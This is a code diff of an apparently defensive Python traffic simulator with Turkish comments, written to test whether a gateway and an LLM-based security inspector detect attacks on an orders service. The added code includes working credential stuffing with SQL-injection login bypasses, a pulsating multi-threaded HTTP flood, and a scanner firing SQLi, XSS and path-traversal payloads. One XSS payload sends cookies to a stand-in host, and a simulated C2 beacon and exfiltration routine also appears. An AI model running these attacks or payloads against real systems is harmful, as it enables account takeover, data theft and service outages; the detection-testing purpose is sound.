@@ -3,6 +3,10 @@ import time
 import random
 import threading
 import logging
+import base64
+import os
+import secrets
+import string
 import httpx
 
 logging.basicConfig(
@@ -30,21 +34,26 @@ def get_spoofed_headers() -> dict:
         "Connection": "keep-alive"
     }
 
-# --- 1. Realistic Credential Stuffing & Low-and-Slow Brute Force ---
+# --- 1. Realistic Credential Stuffing & SQLi Auth Bypass Brute Force ---
 def run_bruteforce(target_url: str, duration: int):
     """
-    Gerçekçi Kaba Kuvvet / Şifre Püskürtme (Credential Stuffing):
-    - User-Agent sahtelemesi (Chrome taklidi - kural motorlarını atlatma)
+    Gerçekçi Çok Vektörlü Kaba Kuvvet & SQL Injection Yetki Aşımı (Auth Bypass):
+    - User-Agent sahtelemesi ve başlık rotasyonu
     - Gerçek sızıntı veri tabanlarından alınmış kullanıcı ve şifre kombinasyonları
-    - Sabit aralık yerine değişken gecikme (jitter: 0.12s - 0.30s)
+    - SQL Injection kimlik doğrulama atlatma (Auth Bypass) payloadları
+    - Değişken jitter (0.10s - 0.28s) ile kural motoru atlatma
     """
-    logger.info("🚨 GERÇEKÇİ BRUTE-FORCE BAŞLATILDI -> Hedef: %s/auth/login | Süre: %ds", target_url, duration)
-    logger.info("Taktik: User-Agent Spoofing (Sahte Chrome) + Değişken Jitter (Akıllı Evasion)")
+    logger.info("🚨 ÇOK VEKTÖRLÜ BRUTE-FORCE & SQLi AUTH BYPASS BAŞLATILDI -> Hedef: %s/auth/login | Süre: %ds", target_url, duration)
+    logger.info("Taktik: Credential Stuffing + SQLi Auth Bypass (' OR '1'='1'--) + Değişken Jitter")
 
-    target_users = ["admin", "root", "support", "administrator", "yasir", "service", "backup", "manager"]
+    target_users = [
+        "admin", "root", "support", "administrator", "yasir", "service", "backup", "manager",
+        "admin' OR '1'='1'--", "' OR 1=1 LIMIT 1--", "admin' #", "' UNION SELECT 'admin','secret123'--"
+    ]
     passwords = [
         "123456", "admin123", "password", "P@ssw0rd2024", "toor", "qwerty123",
-        "welcome1", "12345678", "secret123", "letmein", "login2026", "pass1234"
+        "welcome1", "12345678", "secret123", "letmein", "login2026", "pass1234",
+        "' OR '1'='1", "1' or '1' = '1' --", "admin'/*"
     ]
 
     end_time = time.time() + duration
@@ -57,10 +66,16 @@ def run_bruteforce(target_url: str, duration: int):
         pwd = random.choice(passwords)
         headers = get_spoofed_headers()
 
+        # SQLi URL parametresi enjeksiyonu denemesi (%20 bypass)
+        query_param = ""
+        if random.random() < 0.35:
+            sqli_param = random.choice(["?redirect=admin'--", "?next=1' OR '1'='1", "?from=login' UNION SELECT 1--"])
+            query_param = sqli_param
+
         try:
             with httpx.Client(timeout=1.5) as client:
                 resp = client.post(
-                    f"{target_url}/auth/login",
+                    f"{target_url}/auth/login{query_param}",
                     json={"username": user, "password": pwd},
                     headers=headers
                 )
@@ -69,7 +84,7 @@ def run_bruteforce(target_url: str, duration: int):
                 if resp.status_code == 401:
                     total_401 += 1
                     if total_attempts % 3 == 0:
-                        logger.info("[401] Deneme #%d: '%s:%s' reddedildi (User-Agent: Chrome/128 Spoofed)", total_attempts, user, pwd)
+                        logger.info("[401] Deneme #%d: '%s:%s' reddedildi (User-Agent: Spoofed)", total_attempts, user, pwd)
                 elif resp.status_code == 403:
                     blocked = True
                     logger.warning("🛡️ BAŞARILI SAVUNMA: Gateway (Nginx) IP'yi ENGELLENDİ! (HTTP 403 Forbidden)")
@@ -79,46 +94,50 @@ def run_bruteforce(target_url: str, duration: int):
             pass
 
         # Realistic Jitter to evade simple fixed-window static rate limits
-        time.sleep(random.uniform(0.12, 0.32))
+        time.sleep(random.uniform(0.10, 0.28))
 
     logger.info("Brute-force Tamamlandı. Toplam Deneme: %d, Yetki Hatası (401): %d, Engellendi mi: %s", total_attempts, total_401, blocked)
 
-# --- 2. Realistic Asymmetric Pulsating Wave DoS ---
+# --- 2. Multi-Vector Asymmetric Pulsating Wave L7 DoS ---
 def run_dos(target_url: str, duration: int, rps: int):
     """
-    Gerçekçi Asimetrik Dalgalı DoS (Pulsating Wave HTTP Flood):
-    - Düz bir çizgi yerine darbe dalgaları (Burst Waves: 2.5s şiddetli, 0.5s duraklama)
-    - Hem GET hem de ağır JSON payload'lı POST istekleri (Sunucu kaynaklarını tüketme)
-    - Önbellek atlatma (Cache-Busting parametreleri)
+    Çok Vektörlü Asimetrik L7 DoS (Pulsating Wave + High-Entropy Cache-Buster + Heavy JSON Flood):
+    - Darbe dalgaları (Burst Waves: 2.5s şiddetli, 0.5s duraklama)
+    - Yüksek entropili rastgele hex/sembol önbellek atlatma parametreleri
+    - Ağır ve büyük boyutlu JSON POST /orders istekleri
+    - Sunucu kaynaklarını (CPU/bellek/upstream bağlantı) tüketme taktiği
     """
-    logger.info("🚨 GERÇEKÇİ ASİMETRİK DoS BAŞLATILDI -> Hedef: %s | Hedef RPS: %d | Süre: %ds", target_url, rps, duration)
-    logger.info("Taktik: Pulsating Waves (Mikro-Darbe Dalgaları) + Asimetrik POST Yükü")
+    logger.info("🚨 ÇOK VEKTÖRLÜ ASİMETRİK DoS BAŞLATILDI -> Hedef: %s | Hedef RPS: %d | Süre: %ds", target_url, rps, duration)
+    logger.info("Taktik: Pulsating Waves + Yüksek Entropili Cache-Buster + Asimetrik Heavy POST Flood")
 
     end_time = time.time() + duration
     total_sent = 0
     blocked_count = 0
     lock = threading.Lock()
 
+    worker_count = min(max(rps // 5, 4), 20)
+    base_worker_delay = float(worker_count) / max(rps, 5)
+
     def attack_worker():
         nonlocal total_sent, blocked_count
         while time.time() < end_time:
+            # Pulsating wave: her 4 saniyenin 1 saniyesinde dalga çukuru (trough)
             current_sec = int(time.time()) % 4
-            if current_sec == 3:
-                time.sleep(0.1)
-                continue
+            is_trough = (current_sec == 3)
+            pace_sleep = base_worker_delay * (2.2 if is_trough else 0.85)
 
             headers = get_spoofed_headers()
-            cache_buster = random.randint(100000, 999999)
+            cb = f"{secrets.token_hex(6)}_{random.randint(1000, 9999)}"
 
             try:
                 with httpx.Client(timeout=1.0) as client:
-                    if random.random() < 0.6:
-                        resp = client.get(f"{target_url}/orders?_cb={cache_buster}", headers=headers)
+                    if random.random() < 0.65:
+                        resp = client.get(f"{target_url}/orders?_cb={cb}&v={random.randint(100, 999)}", headers=headers)
                     else:
                         resp = client.post(
                             f"{target_url}/orders",
                             json={
-                                "item_id": f"flood-item-{random.randint(1, 100)}",
+                                "item_id": f"flood-heavy-{random.randint(1, 100)}",
                                 "quantity": random.randint(10, 50),
                                 "price": 9999.0
                             },
@@ -134,10 +153,9 @@ def run_dos(target_url: str, duration: int, rps: int):
             except Exception:
                 pass
 
-            time.sleep(1.0 / max(rps, 5))
+            time.sleep(max(pace_sleep, 0.01))
 
     threads = []
-    worker_count = min(max(rps // 5, 4), 20)
     for _ in range(worker_count):
         t = threading.Thread(target=attack_worker)
         t.daemon = True
@@ -149,58 +167,103 @@ def run_dos(target_url: str, duration: int, rps: int):
 
     logger.info("DoS Tamamlandı. Toplam Gönderilen: %d, Engellenen (403): %d", total_sent, blocked_count)
 
-# --- 3. Realistic Attack Surface Reconnaissance & Directory Fuzzing ---
-def run_scan(target_url: str, count: int = 35):
+# --- 3. OWASP Web Exploit & Attack Surface Recon Scanner ---
+def run_scan(target_url: str, count: int = 40):
     """
-    Gerçekçi Dizin Taraması ve Zafiyet Keşfi (Directory Fuzzing):
-    - OWASP Top 10 ve Gobuster popüler wordlist yolları
-    - Gerçekçi tarayıcı başlıkları ve rastgele parametreler
+    Gelişmiş OWASP Web Zafiyet & Keşif Taraması (Web Exploit & Recon Scanner):
+    - SQL Injection (SQLi) Probları (' UNION SELECT ..., OR 1=1--)
+    - Siteler Arası Betik Çalıştırma (XSS) Probları (<script>, alert, document.cookie)
+    - Dizin ve Yol Geçişi (Path Traversal / LFI: ../../../../etc/passwd, ..%2f..%2f)
+    - Hassas Dosya ve API Fuzzing (.env, .git/config, backup.sql, actuator, swagger)
     """
-    logger.info("🚨 GERÇEKÇİ DİZİN TARAMASI BAŞLATILDI -> Hedef: %s | Uç Nokta Sayısı: %d", target_url, count)
-    logger.info("Taktik: OWASP & Gobuster Hassas Dosya Taraması (.env, git, sql, admin)")
+    logger.info("🚨 OWASP WEB ZAFİYET & KEŞİF TARAMASI BAŞLATILDI -> Hedef: %s | Uç Nokta Sayısı: %d", target_url, count)
+    logger.info("Taktik: SQLi + XSS + Path Traversal/LFI + Hassas Konfigürasyon ve API Fuzzing")
 
-    realistic_wordlist = [
-        "/.env", "/.env.local", "/.git/HEAD", "/.git/config", "/wp-config.php",
-        "/wp-login.php", "/phpmyadmin/index.php", "/phpmyadmin", "/swagger.json",
-        "/v2/api-docs", "/api/v1/debug", "/actuator/env", "/actuator/health",
-        "/admin/backup.sql", "/database.sql", "/config.json", "/server-status",
-        "/.aws/credentials", "/api/private", "/admin/users", "/cgi-bin/test",
-        "/dump.sql", "/backup.tar.gz", "/console", "/debug/vars"
+    exploit_and_recon_payloads = [
+        # SQL Injection Probları
+        "/orders?id=1'%20UNION%20SELECT%20null,username,password%20FROM%20users--",
+        "/orders/verify?token=1'%20OR%201=1--",
+        "/orders?category='OR'a'='a",
+        "/orders?filter=1;WAITFOR%20DELAY%20'0:0:5'--",
+        "/orders?sort=(SELECT(CASE%20WHEN(1=1)%20THEN%201%20ELSE%200%20END))",
+        # XSS Probları
+        "/orders?search=%3Cscript%3Efetch('http://c2.local/steal?c='%2Bdocument.cookie)%3C/script%3E",
+        "/orders?q=javascript:alert(1)",
+        "/orders?name=%3Cimg%20src=x%20onerror=alert(document.domain)%3E",
+        "/orders?keyword=%22%3E%3Csvg/onload=alert('XSS')%3E",
+        # Path Traversal & LFI Probları
+        "/orders/../../../../etc/passwd",
+        "/orders/..%2f..%2f..%2fetc%2fshadow",
+        "/orders/..%252f..%252f..%252fwindows%252fwin.ini",
+        "/orders/....//....//....//etc/hosts",
+        "/orders/%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+        # Hassas Konfigürasyon, Veri Tabanı & Gizli Dosyalar
+        "/.env",
+        "/.env.local",
+        "/.git/HEAD",
+        "/.git/config",
+        "/admin/backup.sql",
+        "/database.sql",
+        "/dump.sql",
+        "/backup.tar.gz",
+        "/config.json",
+        "/.aws/credentials",
+        # Çerçeve ve API Zafiyet Yolları
+        "/actuator/env",
+        "/actuator/health",
+        "/v2/api-docs",
+        "/swagger.json",
+        "/api/v1/debug",
+        "/api/private",
+        "/admin/users",
+        "/server-status",
+        "/phpmyadmin/index.php",
+        "/wp-login.php",
+        "/wp-config.php",
+        "/cgi-bin/test",
+        "/console",
+        "/debug/vars"
     ]
 
     scanned = 0
     blocked = False
 
-    for ep in realistic_wordlist[:count]:
+    for ep in exploit_and_recon_payloads[:count]:
         if blocked:
             break
         headers = get_spoofed_headers()
-        url = f"{target_url}{ep}?v={random.randint(100, 999)}"
+        url = f"{target_url}{ep}"
 
         try:
-            with httpx.Client(timeout=1.0) as client:
+            with httpx.Client(timeout=1.2) as client:
                 resp = client.get(url, headers=headers)
                 scanned += 1
                 if resp.status_code == 404:
-                    logger.info("[404] '%s' tarandı (Bulunamadı)", ep)
+                    logger.info("[404] Zafiyet/Keşif probu tarandı: '%s'", ep)
+                elif resp.status_code in (400, 422, 500):
+                    logger.info("[%d] İstismar probuna sunucu yanıtı: '%s'", resp.status_code, ep)
                 elif resp.status_code == 403:
-                    blocked = True
-                    logger.warning("🛡️ BAŞARILI SAVUNMA: Şüpheli Tarayıcı IP Gateway Seviyesinde ENGELLENDİ!")
-                    break
+                    is_gw_block = ("text/html" in resp.headers.get("content-type", "") or "nginx" in resp.text.lower()) and not ("application/json" in resp.headers.get("content-type", "") and "detail" in resp.text)
+                    if is_gw_block:
+                        blocked = True
+                        logger.warning("🛡️ BAŞARILI SAVUNMA: Şüpheli Tarayıcı/İstismarcı IP Gateway Seviyesinde ENGELLENDİ!")
+                        break
+                    else:
+                        logger.info("[%d] Uygulama yanıtı (Upstream 403): '%s'", resp.status_code, ep)
         except Exception:
             pass
 
-        time.sleep(random.uniform(0.08, 0.18))
+        time.sleep(random.uniform(0.03, 0.07))
 
     logger.info("Tarama Bitti. Taranan: %d, Engelleme: %s", scanned, blocked)
 
-# --- 4. Realistic Flash Crowd (Black Friday / Viral Campaign Surge) ---
+# --- 4. Realistic Flash Crowd (Viral Campaign Surge) ---
 def run_flash_crowd(target_url: str, duration: int, total_requests: int):
     """
     Gerçekçi Meşru İzdiham (Flash Crowd):
     - Farklı X-Forwarded-For (sanal IP) başlıkları ile dağıtık tekil müşteri kimliği simülasyonu
     - %100 Meşru İstekler: Tüm istekler 200 OK döner, hata oranı %0'dır.
-    - Amaç: Güvenlik Müfettişinin (LLM 2) masum müşterileri ayırt edip VETO etmesini test etmek.
+    - Amaç: Güvenlik Müfettişinin (LLM 2) ve DL modelinin masum müşterileri ayırt edip VETO etmesini test etmek.
     """
     logger.info("🌟 MEŞRU FLASH CROWD (İNDİRİM İZDİHAMI) BAŞLATILDI -> Hedef: %s/orders | İstek: %d", target_url, total_requests)
     logger.info("Karakteristik: Çok sayıda tekil müşteri, %0 hata oranı, 200 OK yanıtlar.")
@@ -237,19 +300,18 @@ def run_flash_crowd(target_url: str, duration: int, total_requests: int):
 
     logger.info("Flash Crowd Tamamlandı. Başarılı Alışveriş İsteği: %d (Hata Oranı: %%0)", completed)
 
-# --- 5. Realistic Malware Behavior & Infected Host Simulation ---
+# --- 5. Stealth Malware, C2 Beaconing & Exfiltration ---
 def run_malware(target_url: str, duration: int = 12, infected_ip: str = "172.18.0.99"):
     """
-    Zararlı Yazılım (Malware) Davranışı / Enfekte Host Simülasyonu:
-    DİKKAT: Sistem zararlı yazılımın dosyasını veya sürecini DEĞİL, ağ DAVRANIŞINI tespit eder.
+    Gelişmiş Zararlı Yazılım (Malware) Davranışı & Enfekte Host Simülasyonu:
     Bileşenler:
-      (a) C2 Beaconing: Düşük jitter (~0.75s ±0.02s) ile periyodik C2 heartbeat ping istekleri,
-          sabit ve şüpheli User-Agent ("Backdoor.Beacon/2.1 (x64; Stealth)").
-      (b) Veri Sızdırma (Data Exfiltration): /orders/export uç noktasından büyük hacimli sentetik veri çekimi.
+      (a) Stealth C2 Beaconing: Düşük jitter (~0.75s ±0.02s) ile periyodik C2 heartbeat ping istekleri,
+          yüksek entropili Base64 oturum anahtarları ("session=<high_entropy_b64>").
+      (b) Veri Sızdırma (Data Exfiltration): /orders/export uç noktasından büyük hacimli veri çekimi.
       (c) Yanal Hareket (Lateral Movement Reconnaissance): İç servis uç noktalarını (/auth/tokens, /orders/export, /payment/keys) tarama.
     """
     logger.info("🚨 ZARARLI YAZILIM (MALWARE) DAVRANIŞI SİMÜLASYONU BAŞLATILDI -> Hedef: %s | Süre: %ds", target_url, duration)
-    logger.info("Taktik: Düşük Jitter C2 Beaconing + Toplu Veri Sızdırma (/orders/export) + Yanal Keşif")
+    logger.info("Taktik: Düşük Jitter C2 Beaconing (Base64 Tokens) + Toplu Veri Sızdırma (/orders/export) + Yanal Keşif")
 
     end_time = time.time() + duration
     c2_user_agent = "Backdoor.Beacon/2.1 (x64; Stealth)"
@@ -261,6 +323,8 @@ def run_malware(target_url: str, duration: int = 12, infected_ip: str = "172.18.
     def beacon_worker():
         nonlocal beacon_count, blocked
         while time.time() < end_time and not blocked:
+            # Yüksek entropili C2 şifrelenmiş oturum anahtarı simülasyonu
+            session_b64 = base64.b64encode(secrets.token_bytes(24)).decode("ascii")
             headers = {
                 "User-Agent": c2_user_agent,
                 "X-Forwarded-For": infected_ip,
@@ -268,7 +332,10 @@ def run_malware(target_url: str, duration: int = 12, infected_ip: str = "172.18.
             }
             try:
                 with httpx.Client(timeout=1.5) as client:
-                    resp = client.get(f"{target_url}/orders?beacon=heartbeat&id={beacon_count}", headers=headers)
+                    resp = client.get(
+                        f"{target_url}/orders?beacon=heartbeat&id={beacon_count}&session={session_b64}",
+                        headers=headers
+                    )
                     beacon_count += 1
                     if resp.status_code == 403:
                         blocked = True
